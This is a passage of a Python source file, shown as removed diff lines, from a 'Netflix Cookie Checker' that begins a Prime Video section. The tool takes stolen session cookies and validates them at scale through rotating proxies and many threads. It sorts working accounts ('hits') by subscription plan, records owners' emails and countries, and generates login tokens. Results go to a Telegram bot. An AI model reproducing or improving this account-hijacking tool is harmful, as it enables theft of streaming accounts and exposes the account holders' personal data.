-    lines.append(border_color + "║ │ 🚀 PERFORMANCE" + " " * 83 + "│ ║" + "\033[0m")
-    lines.append(border_color + f"║ │ CPM      : {value_color}{cpm_display}{label_color}{' ' * (86 - len(f'CPM      : {cpm_display}'))}│ ║" + "\033[0m")
-    lines.append(border_color + f"║ │ ELAPSED  : {value_color}{elapsed_display}{label_color}{' ' * (86 - len(f'ELAPSED  : {elapsed_display}'))}│ ║" + "\033[0m")
-    lines.append(border_color + f"║ │ REMAINING: {value_color}{remaining_display}{label_color}{' ' * (86 - len(f'REMAINING: {remaining_display}'))}│ ║" + "\033[0m")
-    lines.append(border_color + "║ └" + "─" * 96 + "┘ ║" + "\033[0m")
-
-    # Hits & Bad box
-    lines.append(border_color + "║ ┌" + "─" * 96 + "┐ ║" + "\033[0m")
-    lines.append(border_color + "║ │ 💎 HITS & BAD" + " " * 84 + "│ ║" + "\033[0m")
-    total_hits = counts.get("hits", 0) + counts.get("free", 0)
-    lines.append(border_color + f"║ │ TOTAL HITS    : {value_color}{total_hits:,}{label_color}{' ' * (86 - len(f'TOTAL HITS    : {total_hits:,}'))}│ ║" + "\033[0m")
-    plan_order = ["premium", "standard", "standard_with_ads", "basic", "mobile", "free"]
-    plan_colors = {
-        "premium": premium_color,
-        "standard": standard_color,
-        "standard_with_ads": std_ads_color,
-        "basic": basic_color,
-        "mobile": mobile_color,
-        "free": free_color,
-    }
-    for plan_key in plan_order:
-        if plan_key in plan_counts and plan_counts[plan_key] > 0:
-            count_val = plan_counts[plan_key]
-            label_plan = plan_labels.get(plan_key, plan_key.capitalize())
-            color = plan_colors.get(plan_key, value_color)
-            lines.append(border_color + f"║ │ ├─ {label_plan:<12}: {color}{count_val:,}{label_color}{' ' * (86 - len(f'├─ {label_plan:<12}: {count_val:,}'))}│ ║" + "\033[0m")
-    active_subs = counts.get("hits", 0) - counts.get("on_hold", 0)
-    lines.append(border_color + f"║ │ ⏰ Active Subs : {active_color}{active_subs:,}{label_color}{' ' * (86 - len(f'⏰ Active Subs : {active_subs:,}'))}│ ║" + "\033[0m")
-    lines.append(border_color + f"║ │ BAD ACCOUNTS  : {bad_color}{counts.get('bad', 0):,}{label_color}{' ' * (86 - len(f'BAD ACCOUNTS  : {counts.get("bad", 0):,}'))}│ ║" + "\033[0m")
-    lines.append(border_color + f"║ │ ERRORS        : {error_color}{counts.get('errors', 0):,}{label_color}{' ' * (86 - len(f'ERRORS        : {counts.get("errors", 0):,}'))}│ ║" + "\033[0m")
-    unknown_count = counts.get("unknown", 0)
-    lines.append(border_color + f"║ │ UNKNOWN       : {unknown_color}{unknown_count:,}{label_color}{' ' * (86 - len(f'UNKNOWN       : {unknown_count:,}'))}│ ║" + "\033[0m")
-    lines.append(border_color + "║ └" + "─" * 96 + "┘ ║" + "\033[0m")
-
-    # Last Hit box
-    if last_hit_info:
-        lines.append(border_color + "║ ┌" + "─" * 96 + "┐ ║" + "\033[0m")
-        display_hit = last_hit_info[:94] + ".." if len(last_hit_info) > 96 else last_hit_info
-        lines.append(border_color + f"║ │ 🔥 LAST HIT{value_color} {display_hit}{label_color}{' ' * (86 - len(display_hit))}│ ║" + "\033[0m")
-        lines.append(border_color + "║ └" + "─" * 96 + "┘ ║" + "\033[0m")
-
-    # System box
-    lines.append(border_color + "║ ┌" + "─" * 96 + "┐ ║" + "\033[0m")
-    lines.append(border_color + "║ │ ⚙️ SYSTEM" + " " * 89 + "│ ║" + "\033[0m")
-    pid = os.getpid()
-    lines.append(border_color + f"║ │ THREADS : {value_color}{num_threads}{label_color}{' ' * (86 - len(f'THREADS : {num_threads}'))}│ ║" + "\033[0m")
-    lines.append(border_color + f"║ │ PID     : {value_color}{pid}{label_color}{' ' * (86 - len(f'PID     : {pid}'))}│ ║" + "\033[0m")
-    lines.append(border_color + "║ └" + "─" * 96 + "┘ ║" + "\033[0m")
-    lines.append(bottom_line)
-    clear_screen()
-    for line in lines:
-        print(color_text(line, border_color, colored))
-
-# ----------------------------------------------------------------------
-# Dynamic cookie source handling
-# ----------------------------------------------------------------------
-def get_cookie_tasks_from_source(source_path):
-    """Return list of task dicts from folder or single file."""
-    tasks = []
-    if os.path.isfile(source_path):
-        # Single file
-        try:
-            with open(source_path, "r", encoding="utf-8", errors="ignore") as f:
-                content = f.read()
-            bundles = extract_netflix_cookie_bundles(content)
-            if not bundles:
-                tasks.append({"kind": "missing_cookies", "cookie_file": os.path.basename(source_path), "cookie_path": source_path})
-                return tasks
-            total = len(bundles)
-            for b in bundles:
-                tasks.append({
-                    "kind": "bundle",
-                    "cookie_file": os.path.basename(source_path),
-                    "cookie_path": source_path,
-                    "bundle": b,
-                    "bundle_index": b.get("index", 1),
-                    "bundle_total": total,
-                    "bundle_file": build_bundle_filename(os.path.basename(source_path), b.get("index", 1), total),
-                    "bundle_label": build_bundle_display_name(os.path.basename(source_path), b.get("index", 1), total),
-                    "remove_source_during_result": total <= 1,
-                })
-        except Exception:
-            tasks.append({"kind": "read_error", "cookie_file": os.path.basename(source_path), "cookie_path": source_path})
-        return tasks
-    elif os.path.isdir(source_path):
-        for fname in os.listdir(source_path):
-            if not fname.lower().endswith((".txt", ".json")):
-                continue
-            path = os.path.join(source_path, fname)
-            try:
-                with open(path, "r", encoding="utf-8", errors="ignore") as f:
-                    content = f.read()
-                bundles = extract_netflix_cookie_bundles(content)
-                if not bundles:
-                    tasks.append({"kind": "missing_cookies", "cookie_file": fname, "cookie_path": path})
-                    continue
-                total = len(bundles)
-                for b in bundles:
-                    tasks.append({
-                        "kind": "bundle",
-                        "cookie_file": fname,
-                        "cookie_path": path,
-                        "bundle": b,
-                        "bundle_index": b.get("index", 1),
-                        "bundle_total": total,
-                        "bundle_file": build_bundle_filename(fname, b.get("index", 1), total),
-                        "bundle_label": build_bundle_display_name(fname, b.get("index", 1), total),
-                        "remove_source_during_result": total <= 1,
-                    })
-            except Exception:
-                tasks.append({"kind": "read_error", "cookie_file": fname, "cookie_path": path})
-        return tasks
-    else:
-        return []
-
-# ----------------------------------------------------------------------
-# Modified check_cookies function (uses dynamic source, new output structure)
-# ----------------------------------------------------------------------
-def check_cookies(cookie_source, num_threads=30, config=None):
-    if config is None:
-        config = copy.deepcopy(DEFAULT_CONFIG)
-    create_base_folders()
-    counts = {"hits": 0, "free": 0, "bad": 0, "duplicate": 0, "on_hold": 0, "errors": 0, "unknown": 0}
-    plan_counts = {}
-    plan_labels = {}
-    stop_requested = threading.Event()
-    display_mode = str(config.get("display", {}).get("mode", "log")).lower()
-    if display_mode not in ("log", "simple"):
-        display_mode = "log"
-
-    # New output directories
-    timestamp = get_timestamp_folder()
-    base_output_dir = os.path.join("Results", f"Cookies_Method_{timestamp}")
-    base_active_dir = os.path.join("Results", f"Active_Subscriptions_{timestamp}")
-    os.makedirs(base_output_dir, exist_ok=True)
-    os.makedirs(base_active_dir, exist_ok=True)
-
-    proxies = load_proxies()
-    retries_cfg = config.get("retries", {})
-    performance_cfg = config.get("performance", {})
-    max_retry_attempts = retries_cfg.get("error_proxy_attempts", 5)
-    nftoken_retry_attempts = retries_cfg.get("nftoken_attempts", 5)
-    request_timeout_seconds = performance_cfg.get("request_timeout_seconds", 15)
-    fallback_account_page = bool(performance_cfg.get("fallback_account_page", False))
-    retry_incomplete_info = bool(performance_cfg.get("retry_incomplete_info", False))
-    nftoken_for_free = bool(performance_cfg.get("nftoken_for_free", False))
-    try:
-        max_retry_attempts = max(1, int(max_retry_attempts))
-    except Exception:
-        max_retry_attempts = 3
-    try:
-        nftoken_retry_attempts = max(1, int(nftoken_retry_attempts))
-    except Exception:
-        nftoken_retry_attempts = 1
-    try:
-        request_timeout_seconds = max(5, int(request_timeout_seconds))
-    except Exception:
-        request_timeout_seconds = 15
-    retryable_status_codes = {403, 429, 500, 502, 503, 504}
-
-    # Get tasks from source
-    cookie_tasks = get_cookie_tasks_from_source(cookie_source)
-    if not cookie_tasks:
-        print("No valid cookie files found in the specified source.")
-        return
-
-    cookies_total = len(cookie_tasks)
-    cookies_left = [cookies_total]
-    task_queue = queue.Queue()
-    for cookie_task in cookie_tasks:
-        task_queue.put(cookie_task)
-
-    # Dashboard variables
-    start_time = datetime.now()
-    last_hit_info = [None]  # mutable list to allow update from threads
-    last_hit_lock = threading.Lock()
-
-    if display_mode == "log":
-        print(f"Total cookies: {cookies_total}")
-        print(f"Total proxies: {len(proxies)}")
-        print(f"Number of threads: {num_threads}")
-        print("\nStarting cookie checking...\n")
-    else:
-        render_fancy_dashboard(counts, plan_counts, plan_labels, cookies_left[0], cookies_total, True,
-                               start_time=start_time, last_hit_info=last_hit_info[0], num_threads=num_threads)
-
-    header_lock = threading.Lock()
-
-    def update_title():
-        valid = counts["hits"] + counts["free"]
-        set_console_title(
-            f"CookiesLeft {cookies_left[0]}/{cookies_total} Valid {valid} "
-            f"Failed {counts['bad']} Duplicate {counts['duplicate']} OnHold {counts['on_hold']} Errors {counts['errors']}"
-        )
-
-    def get_next_proxy(used_proxy_indices):
-        if not proxies:
-            return None, None
-        available = [idx for idx in range(len(proxies)) if idx not in used_proxy_indices]
-        if not available:
-            available = list(range(len(proxies)))
-        chosen_index = random.choice(available)
-        return proxies[chosen_index], chosen_index
-
-    def handle_result(info, netscape_content, cookie_path, cookie_file, is_subscribed, cookie_dict, remove_source=True):
-        # Extract email and country for filename
-        email = decode_netflix_value(info.get("email"))
-        country = decode_netflix_value(info.get("countryOfSignup")) or "Unknown"
-        safe_country = re.sub(r'[<>:"/\\|?*]+', '_', country).strip()
-        safe_email = re.sub(r'[<>:"/\\|?*]+', '_', email) if email else "unknown"
-        if not safe_email:
-            safe_email = f"user_{random.randint(1000,9999)}"
-        filename = f"{safe_country}_{safe_email}.txt"
-
-        plan_key, plan_folder_label, _ = derive_output_plan_bucket(info, is_subscribed)
-        account_on_hold = is_subscribed and is_on_hold_account(info)
-
-        # Determine output subfolder
-        if is_subscribed:
-            if account_on_hold:
-                subfolder = "On Hold"
-            else:
-                subfolder = plan_folder_label
-        else:
-            subfolder = get_canonical_output_label("free")
-
-        output_subdir = os.path.join(base_output_dir, subfolder)
-        os.makedirs(output_subdir, exist_ok=True)
-        output_path = os.path.join(output_subdir, filename)
-
-        # Generate NFToken if needed
-        should_generate_nftoken = get_nftoken_mode(config) != "false" and (is_subscribed or nftoken_for_free)
-        nftoken_data = None
-        if should_generate_nftoken:
-            nftoken_data, _ = create_nftoken(cookie_dict, nftoken_retry_attempts)
-        formatted_cookie = format_cookie_file(info, netscape_content, config, is_subscribed, nftoken_data)
-        write_text_file_safely(output_path, formatted_cookie)
-
-        # Save to active subscriptions folder if eligible
-        if is_subscribed and is_active_subscription(info):
-            active_subdir = os.path.join(base_active_dir, plan_folder_label)
-            os.makedirs(active_subdir, exist_ok=True)
-            active_path = os.path.join(active_subdir, filename)
-            write_text_file_safely(active_path, formatted_cookie)
-
-        # Remove source cookie file if requested
-        if remove_source and os.path.exists(cookie_path):
-            os.remove(cookie_path)
-
-        # Send notifications
-        send_notifications(config, info, is_subscribed, filename, formatted_cookie, netscape_content, nftoken_data)
-        return ("success" if is_subscribed else "free"), plan_key, plan_folder_label, account_on_hold
-
-    def record_result(result_type, cookie_label, plan_key=None, plan_name=None, result_reason=None, result_country=None, result_on_hold=False, info=None):
-        nonlocal last_hit_info
-        with header_lock:
-            if result_type == "success":
-                counts["hits"] += 1
-                if result_on_hold:
-                    counts["on_hold"] += 1
-                if plan_key:
-                    plan_counts[plan_key] = plan_counts.get(plan_key, 0) + 1
-                    if plan_name:
-                        plan_labels[plan_key] = plan_name
-            elif result_type == "free":
-                counts["free"] += 1
-                if plan_key:
-                    plan_counts[plan_key] = plan_counts.get(plan_key, 0) + 1
-                    if plan_name:
-                        plan_labels[plan_key] = plan_name
-            elif result_type == "failed":
-                counts["bad"] += 1
-            elif result_type == "duplicate":
-                counts["duplicate"] += 1
-            else:
-                counts["errors"] += 1
-            cookies_left[0] -= 1
-            update_title()
-
-            # Update last hit info if valid
-            if result_type in ("success", "free") and info:
-                email = normalize_output_value(info.get("email")) or "unknown"
-                country = normalize_output_value(info.get("countryOfSignup")) or "Unknown"
-                plan, _ = derive_plan_info(info, result_type == "success")
-                with last_hit_lock:
-                    last_hit_info[0] = f"{email} | {plan} | {country}"
-            if display_mode == "log":
-                print_status_message(
-                    result_type if result_type in {"success", "free", "failed", "duplicate", "error"} else "error",
-                    cookie_label,
-                    result_country,
-                    plan_name,
-                    result_reason,
-                )
-            else:
-                render_fancy_dashboard(counts, plan_counts, plan_labels, cookies_left[0], cookies_total, True,
-                                       start_time=start_time, last_hit_info=last_hit_info[0], num_threads=num_threads)
-
-    def process_task(task):
-        task_kind = task.get("kind")
-        cookie_file = task.get("cookie_file")
-        cookie_path = task.get("cookie_path")
-
-        if task_kind == "read_error":
-            result_reason = "file read error"
-            try:
-                move_cookie_with_reason(cookie_path, broken_folder, cookie_file, result_reason)
-            except Exception:
-                pass
-            record_result("error", cookie_file, result_reason=result_reason)
-            return
-        if task_kind == "missing_cookies":
-            result_reason = "missing required cookies"
-            try:
-                move_cookie_with_reason(cookie_path, failed_folder, cookie_file, result_reason)
-            except Exception:
-                pass
-            record_result("failed", cookie_file, result_reason=result_reason)
-            return
-
-        bundle = task.get("bundle") or {}
-        netscape_content = bundle.get("netscape_text", "")
-        bundle_file = task.get("bundle_file") or cookie_file
-        bundle_label = task.get("bundle_label") or cookie_file
-        remove_source_during_result = task.get("remove_source_during_result", True)
-
-        plan_key = None
-        plan_name = None
-        result_type = None
-        result_reason = None
-        result_country = None
-        result_on_hold = False
-        info = None
-
-        try:
-            cookies = bundle.get("cookies") or cookies_dict_from_netscape(netscape_content)
-            if not cookies or not has_required_netflix_cookies(cookies):
-                result_type = "failed"
-                result_reason = "missing required cookies"
-                if remove_source_during_result:
-                    move_cookie_with_reason(cookie_path, failed_folder, cookie_file, result_reason)
-                else:
-                    write_cookie_with_reason(failed_folder, bundle_file, result_reason, netscape_content)
-                return
-
-            session = requests.Session()
-            session.cookies.update(cookies)
-            used_proxy_indices = set()
-            response_text = None
-            status_code = None
-            extracted_info = None
-            last_exception = None
-            for attempt in range(max_retry_attempts):
-                proxy, proxy_index = get_next_proxy(used_proxy_indices)
-                if proxy_index is not None:
-                    used_proxy_indices.add(proxy_index)
-                try:
-                    response_text, status_code, extracted_info = get_account_page(
-                        session,
-                        proxy,
-                        request_timeout=request_timeout_seconds,
-                        fallback_account_page=fallback_account_page,
-                    )
-                    if status_code == 200 and response_text:
-                        if retry_incomplete_info and attempt < max_retry_attempts - 1:
-                            if not (extracted_info and has_complete_account_info(extracted_info)):
-                                continue
-                        break
-                    if status_code in retryable_status_codes and attempt < max_retry_attempts - 1:
-                        continue
-                    break
-                except Exception as req_error:
-                    last_exception = req_error
-                    if attempt < max_retry_attempts - 1:
-                        continue
-            if status_code == 200 and response_text:
-                info = extracted_info or extract_info(response_text)
-                if info.get("countryOfSignup") and info.get("countryOfSignup") != "null":
-                    is_subscribed = is_subscribed_account(info)
-                    result_country = info.get("countryOfSignup")
-                    result_type, plan_key, plan_name, result_on_hold = handle_result(
-                        info,
-                        netscape_content,
-                        cookie_path,
-                        bundle_file,
-                        is_subscribed,
-                        cookies,
-                        remove_source=remove_source_during_result,
-                    )
-                else:
-                    result_type = "failed"
-                    result_reason = "incomplete account page"
-                    if remove_source_during_result:
-                        move_cookie_with_reason(cookie_path, failed_folder, cookie_file, result_reason)
-                    else:
-                        write_cookie_with_reason(failed_folder, bundle_file, result_reason, netscape_content)
-            elif last_exception is not None or status_code in retryable_status_codes:
-                result_type = "error"
-                if status_code in retryable_status_codes:
-                    result_reason = describe_http_error(status_code)
-                elif isinstance(last_exception, requests.exceptions.Timeout):
-                    result_reason = "timeout"
-                elif isinstance(last_exception, requests.exceptions.ProxyError):
-                    result_reason = "proxy error"
-                else:
-                    result_reason = "proxy error"
-                if remove_source_during_result:
-                    move_cookie_with_reason(cookie_path, broken_folder, cookie_file, result_reason)
-                else:
-                    write_cookie_with_reason(broken_folder, bundle_file, result_reason, netscape_content)
-            else:
-                result_type = "failed"
-                result_reason = "incomplete account page"
-                if remove_source_during_result:
-                    move_cookie_with_reason(cookie_path, failed_folder, cookie_file, result_reason)
-                else:
-                    write_cookie_with_reason(failed_folder, bundle_file, result_reason, netscape_content)
-        except Exception:
-            result_type = "error"
-            result_reason = result_reason or "proxy error"
-            try:
-                if remove_source_during_result:
-                    move_cookie_with_reason(cookie_path, broken_folder, cookie_file, result_reason)
-                else:
-                    write_cookie_with_reason(broken_folder, bundle_file, result_reason, netscape_content)
-            except Exception:
-                pass
-        finally:
-            record_result(
-                result_type or "error",
-                bundle_label,
-                plan_key=plan_key,
-                plan_name=plan_name,
-                result_reason=result_reason,
-                result_country=result_country,
-                result_on_hold=result_on_hold,
-                info=info,
-            )
-
-    update_title()
-
-    def worker():
-        while not stop_requested.is_set():
-            try:
-                task = task_queue.get_nowait()
-            except queue.Empty:
-                break
-            process_task(task)
-
-    threads = []
-    for _ in range(num_threads):
-        t = threading.Thread(target=worker, daemon=True)
-        threads.append(t)
-    try:
-        for t in threads:
-            t.start()
-        while any(t.is_alive() for t in threads):
-            for t in threads:
-                t.join(timeout=0.2)
-    except KeyboardInterrupt:
-        stop_requested.set()
-        if display_mode == "simple":
-            print(color_text("\nStopping... please wait.", "\033[93m", True))
-        else:
-            print("\nStopping... please wait.")
-        for t in threads:
-            t.join(timeout=1)
-        set_console_title("NetflixChecker - Stopped")
-        return
-    valid = counts["hits"] + counts["free"]
-    set_console_title(
-        f"NetflixChecker - Finished Valid {valid} Failed {counts['bad']} "
-        f"Duplicate {counts['duplicate']} OnHold {counts['on_hold']} Errors {counts['errors']}"
-    )
-    if display_mode == "simple":
-        render_fancy_dashboard(counts, plan_counts, plan_labels, cookies_left[0], cookies_total, True,
-                               start_time=start_time, last_hit_info=last_hit_info[0], num_threads=num_threads)
-        print(color_text("\nFinished Checking", "\033[92m", True))
-    else:
-        label_code = "\033[94m"
-        value_code = "\033[93m"
-        good_code = "\033[92m"
-        free_code = "\033[95m"
-        bad_code = "\033[91m"
-        line = "==================== Final Summary ===================="
-        print(color_text("\n\n" + line, "\033[95m", True))
-        print(color_text("Checked   :", label_code, True), color_text(str(cookies_total), value_code, True))
-        print(color_text("Good      :", label_code, True), color_text(str(counts["hits"]), good_code, True))
-        print(color_text("Free      :", label_code, True), color_text(str(counts["free"]), free_code, True))
-        print(color_text("Bad       :", label_code, True), color_text(str(counts["bad"]), bad_code, True))
-        print(color_text("Duplicate :", label_code, True), color_text(str(counts["duplicate"]), value_code, True))
-        print(color_text("OnHold    :", label_code, True), color_text(str(counts["on_hold"]), value_code, True))
-        print(color_text("Errors    :", label_code, True), color_text(str(counts["errors"]), bad_code, True))
-        print(color_text(line, "\033[95m", True))
-
-# ----------------------------------------------------------------------
-# Main function with logo and Telegram settings prompt
-# ----------------------------------------------------------------------
-def show_logo():
-    border = "\033[90m"
-    clear_screen()
-    logo = border + "╔" + "═"*98 + "╗" + "\033[0m\n"
-    logo += border + "║" + " "*30 + "Netflix Cookie Checker"  + " "*46 + "║" + "\033[0m\n"
-    logo += border + "╚" + "═"*98 + "╝" + "\033[0m"
-    print(logo)
-
-def update_telegram_settings(config):
-    print("\nDo you want to change Telegram Bot Token and Chat ID? [y/N]: ", end="")
-    ans = input().strip().lower()
-    if ans in ("y", "yes"):
-        new_token = input("Enter Bot Token: ").strip()
-        new_chat = input("Enter Chat ID: ").strip()
-        if new_token and new_chat:
-            config["notifications"]["telegram"]["bot_token"] = new_token
-            config["notifications"]["telegram"]["chat_id"] = new_chat
-            with open("config.json", "w", encoding="utf-8") as f:
-                json.dump(config, f, indent=4, ensure_ascii=False)
-            print(color_text("\n✅ Telegram settings updated successfully!", "\033[92m", True))
-        else:
-            print(color_text("Invalid input. Settings unchanged.", "\033[93m", True))
-    return config
-
-def print_config_summary(config, config_source):
-    # This function already defined above, but we need to ensure it's here
-    # It was defined earlier in the file. To avoid duplication, we rely on the earlier definition.
-    # If you get an error, uncomment the version from the beginning of the file.
-    pass
-
-def main():
-    create_base_folders()
-    cleanup_stale_temp_files()
-    config, config_source = load_config()
-    show_logo()
-    check_for_updates()
-    config = update_telegram_settings(config)
-    print_config_summary(config, config_source)
-    print("\nEnter path to cookie folder or single cookie file: ", end="")
-    cookie_path = input().strip()
-    if not cookie_path or not os.path.exists(cookie_path):
-        print("Invalid path. Exiting.")
-        return
-    try:
-        threads = int(input("Enter number of threads (default 30): ") or 30)
-        if threads < 1 or threads > 300:
-            raise ValueError
-    except:
-        threads = 30
-    check_cookies(cookie_path, threads, config)
-    input("\nPress Enter to exit...")
-
-# ======================================================================
-# PRIME VIDEO SOURCE (unchanged)
-# ======================================================================
-COOKIES_DIR = "Cookies"
-HITS_DIR = "/var/data/cookie folder/hits{primevideo}"
-PROXY_FILE = "{}"
-TIMEOUT = 30
-
-AMZ_CBL_URL = "https://www.amazon.com/a/code"
-
-PV_BROWSER_UA = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
-                 "(KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36")
-
-DEF_HDRS = {
-    "User-Agent": PV_BROWSER_UA,
-    "Accept-Language": "en-US,en;q=0.9",
-    "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
-}
-
-REQUIRED_COOKIES = ("at-main", "at-main-av", "session-token")
-SESSION_KEYS = ("session-token", "sessionId", "session-id", "at-main", "at-main-av")
-
-TRANSLATE = {
-    "AF": "Afghanistan", "AX": "Aland Islands", "AL": "Albania", "DZ": "Algeria",
-    "AS": "American Samoa", "AD": "Andorra", "AO": "Angola", "AI": "Anguilla",
-    "AQ": "Antarctica", "AG": "Antigua and Barbuda", "AR": "Argentina", "AM": "Armenia",
-    "AW": "Aruba", "AU": "Australia", "AT": "Austria", "AZ": "Azerbaijan",
-    "BS": "Bahamas", "BH": "Bahrain", "BD": "Bangladesh", "BB": "Barbados",
-    "BY": "Belarus", "BE": "Belgium", "BZ": "Belize", "BJ": "Benin", "BM": "Bermuda",
-    "BT": "Bhutan", "BO": "Bolivia", "BQ": "Bonaire", "BA": "Bosnia and Herzegovina",
-    "BW": "Botswana", "BV": "Bouvet Island", "BR": "Brazil",
-    "IO": "British Indian Ocean Territory", "BN": "Brunei", "BG": "Bulgaria",
-    "BF": "Burkina Faso", "BI": "Burundi", "KH": "Cambodia", "CM": "Cameroon",
-    "CA": "Canada", "CV": "Cape Verde", "KY": "Cayman Islands",
-    "CF": "Central African Republic", "TD": "Chad", "CL": "Chile", "CN": "China",
-    "CX": "Christmas Island", "CC": "Cocos Islands", "CO": "Colombia", "KM": "Comoros",
-    "CG": "Congo", "CD": "DR Congo", "CK": "Cook Islands", "CR": "Costa Rica",
-    "CI": "Cote d'Ivoire", "HR": "Croatia", "CU": "Cuba", "CW": "Curacao",
-    "CY": "Cyprus", "CZ": "Czech Republic", "DK": "Denmark", "DJ": "Djibouti",
-    "DM": "Dominica", "DO": "Dominican Republic", "EC": "Ecuador", "EG": "Egypt",
-    "SV": "El Salvador", "GQ": "Equatorial Guinea", "ER": "Eritrea", "EE": "Estonia",
-    "ET": "Ethiopia", "FK": "Falkland Islands", "FO": "Faroe Islands", "FJ": "Fiji",
-    "FI": "Finland", "FR": "France", "GF": "French Guiana", "PF": "French Polynesia",
-    "TF": "French Southern Territories", "GA": "Gabon", "GM": "Gambia", "GE": "Georgia",
-    "DE": "Germany", "GH": "Ghana", "GI": "Gibraltar", "GR": "Greece",
-    "GL": "Greenland", "GD": "Grenada", "GP": "Guadeloupe", "GU": "Guam",
-    "GT": "Guatemala", "GG": "Guernsey", "GN": "Guinea", "GW": "Guinea-Bissau",
-    "GY": "Guyana", "HT": "Haiti", "HM": "Heard Island", "VA": "Vatican City",
-    "HN": "Honduras", "HK": "Hong Kong", "HU": "Hungary", "IS": "Iceland",
-    "IN": "India", "ID": "Indonesia", "IR": "Iran", "IQ": "Iraq", "IE": "Ireland",
-    "IM": "Isle of Man", "IL": "Israel", "IT": "Italy", "JM": "Jamaica", "JP": "Japan",
-    "JE": "Jersey", "JO": "Jordan", "KZ": "Kazakhstan", "KE": "Kenya", "KI": "Kiribati",
-    "KP": "North Korea", "KR": "South Korea", "KW": "Kuwait", "KG": "Kyrgyzstan",
-    "LA": "Laos", "LV": "Latvia", "LB": "Lebanon", "LS": "Lesotho", "LR": "Liberia",
-    "LY": "Libya", "LI": "Liechtenstein", "LT": "Lithuania", "LU": "Luxembourg",
-    "MO": "Macao", "MK": "North Macedonia", "MG": "Madagascar", "MW": "Malawi",
-    "MY": "Malaysia", "MV": "Maldives", "ML": "Mali", "MT": "Malta",
-    "MH": "Marshall Islands", "MQ": "Martinique", "MR": "Mauritania", "MU": "Mauritius",
-    "YT": "Mayotte", "MX": "Mexico", "FM": "Micronesia", "MD": "Moldova", "MC": "Monaco",
-    "MN": "Mongolia", "ME": "Montenegro", "MS": "Montserrat", "MA": "Morocco",
-    "MZ": "Mozambique", "MM": "Myanmar", "NA": "Namibia", "NR": "Nauru", "NP": "Nepal",
-    "NL": "Netherlands", "NC": "New Caledonia", "NZ": "New Zealand", "NI": "Nicaragua",
-    "NE": "Niger", "NG": "Nigeria", "NU": "Niue", "NF": "Norfolk Island",
-    "MP": "Northern Mariana Islands", "NO": "Norway", "OM": "Oman", "PK": "Pakistan",
-    "PW": "Palau", "PS": "Palestine", "PA": "Panama", "PG": "Papua New Guinea",
-    "PY": "Paraguay", "PE": "Peru", "PH": "Philippines", "PN": "Pitcairn", "PL": "Poland",
-    "PT": "Portugal", "PR": "Puerto Rico", "QA": "Qatar", "RE": "Reunion", "RO": "Romania",
-    "RU": "Russia", "RW": "Rwanda", "BL": "Saint Barthelemy", "SH": "Saint Helena",
-    "KN": "Saint Kitts and Nevis", "LC": "Saint Lucia", "MF": "Saint Martin",
-    "PM": "Saint Pierre and Miquelon", "VC": "Saint Vincent", "WS": "Samoa",
-    "SM": "San Marino", "ST": "Sao Tome and Principe", "SA": "Saudi Arabia",
-    "SN": "Senegal", "RS": "Serbia", "SC": "Seychelles", "SL": "Sierra Leone",
-    "SG": "Singapore", "SX": "Sint Maarten", "SK": "Slovakia", "SI": "Slovenia",
-    "SB": "Solomon Islands", "SO": "Somalia", "ZA": "South Africa",
-    "GS": "South Georgia", "SS": "South Sudan", "ES": "Spain", "LK": "Sri Lanka",
-    "SD": "Sudan", "SR": "Suriname", "SJ": "Svalbard", "SZ": "Eswatini",
-    "SE": "Sweden", "CH": "Switzerland", "SY": "Syria", "TW": "Taiwan",
-    "TJ": "Tajikistan", "TZ": "Tanzania", "TH": "Thailand", "TL": "Timor-Leste",
-    "TG": "Togo", "TK": "Tokelau", "TO": "Tonga", "TT": "Trinidad and Tobago",
-    "TN": "Tunisia", "TR": "Turkey", "TM": "Turkmenistan", "TC": "Turks and Caicos",
-    "TV": "Tuvalu", "UG": "Uganda", "UA": "Ukraine", "AE": "United Arab Emirates",
-    "GB": "United Kingdom", "US": "United States", "UM": "US Minor Outlying Islands",
-    "UY": "Uruguay", "UZ": "Uzbekistan", "VU": "Vanuatu", "VE": "Venezuela",
-    "VN": "Vietnam", "VG": "British Virgin Islands", "VI": "US Virgin Islands",
-    "WF": "Wallis and Futuna", "EH": "Western Sahara", "YE": "Yemen",
-    "ZM": "Zambia", "ZW": "Zimbabwe",
-}
-
-
-def parse_proxy_line(line):
-    line = line.strip()
-    if not line or line.startswith("#"):
-        return None
-    line = re.sub(r"^([a-zA-Z][a-zA-Z0-9+.-]*):/+", r"\1://", line)
-    line = re.sub(r"\s+", " ", line).strip()
-    m = re.match(
-        r"^(?P<scheme>https?|socks5h?|socks4a?)://"
-        r"(?:(?P<user>[^:@\s]+):(?P<password>[^@\s]+)@)?"
-        r"(?P<host>\[[^\]]+\]|[^:\s]+):(?P<port>\d+)$", line, re.IGNORECASE)
-    if m:
-        d = m.groupdict()
-        host = d["host"].strip().strip("[]")
-        url = f"{d['scheme']}://{d['user']}:{d['password']}@{host}:{d['port']}" if d.get("user") else f"{d['scheme']}://{host}:{d['port']}"
-        return {"http": url, "https": url}
-    m = re.match(r"^(?P<user>[^:@\s]+):(?P<password>[^@\s]+)@(?P<host>[^:\s]+):(?P<port>\d+)$", line)
-    if m:
-        d = m.groupdict()
-        return {"http": f"http://{d['user']}:{d['password']}@{d['host']}:{d['port']}", "https": f"http://{d['user']}:{d['password']}@{d['host']}:{d['port']}"}
-    m = re.match(r"^(?P<host>[^:\s]+):(?P<port>\d+)@(?P<user>[^:@\s]+):(?P<password>[^@\s]+)$", line)
-    if m:
-        d = m.groupdict()
-        return {"http": f"http://{d['user']}:{d['password']}@{d['host']}:{d['port']}", "https": f"http://{d['user']}:{d['password']}@{d['host']}:{d['port']}"}
-    m = re.match(r"^(?P<host>[^:\s]+):(?P<port>\d+)$", line)
-    if m:
-        d = m.groupdict()
-        return {"http": f"http://{d['host']}:{d['port']}", "https": f"http://{d['host']}:{d['port']}"}
-    parts = line.split(":")
-    if len(parts) == 4:
-        a, b, c, d = parts
-        if b.isdigit() and not d.isdigit():
-            return {"http": f"http://{c}:{d}@{a}:{b}", "https": f"http://{c}:{d}@{a}:{b}"}
-        if d.isdigit() and not b.isdigit():
-            return {"http": f"http://{a}:{b}@{c}:{d}", "https": f"http://{a}:{b}@{c}:{d}"}
-    for sep in (r"\s+", r"\|", r";", r","):
-        m = re.match(rf"^(?P<host>[^:\s]+):(?P<port>\d+){sep}(?P<user>[^:\s]+):(?P<password>\S+)$", line)
-        if m:
-            d = m.groupdict()
